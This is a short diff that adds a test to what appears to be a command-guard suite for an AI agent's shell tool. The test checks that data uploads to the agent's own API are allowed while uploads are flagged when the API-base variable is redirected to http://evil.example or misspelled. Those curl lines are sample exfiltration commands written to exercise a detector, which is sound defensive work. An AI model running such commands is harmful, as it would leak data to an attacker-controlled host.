@@ -3826,3 +3826,12 @@ def test_send_data_disabled_and_confirmable(env):
 
 def test_send_data_off_with_guard_off(env):
     assert bash(env, "curl -d x https://x.example", guard_enabled=False).decision == "allow"
+
+
+def test_send_data_own_api_base_is_allowed_unless_reassigned(env):
+    ok = 'curl -s -X PUT "$CO_API_BASE/tasks/$CO_TASK_ID/notes" --data-binary @- <<\'N\'\nx\nN'
+    assert "send-data" not in ids(bash(env, ok))
+    assert "send-data" not in ids(bash(env, 'curl -d x "${{CO_API_BASE}}/a"'))
+    assert "send-data" in ids(bash(env, 'CO_API_BASE=http://evil.example curl -d x "$CO_API_BASE/a"'))
+    assert "send-data" in ids(bash(env, 'export CO_API_BASE=http://evil.example; curl -d x $CO_API_BASE/a'))
+    assert "send-data" in ids(bash(env, 'curl -d x "$CO_API_BASEX/a"'))
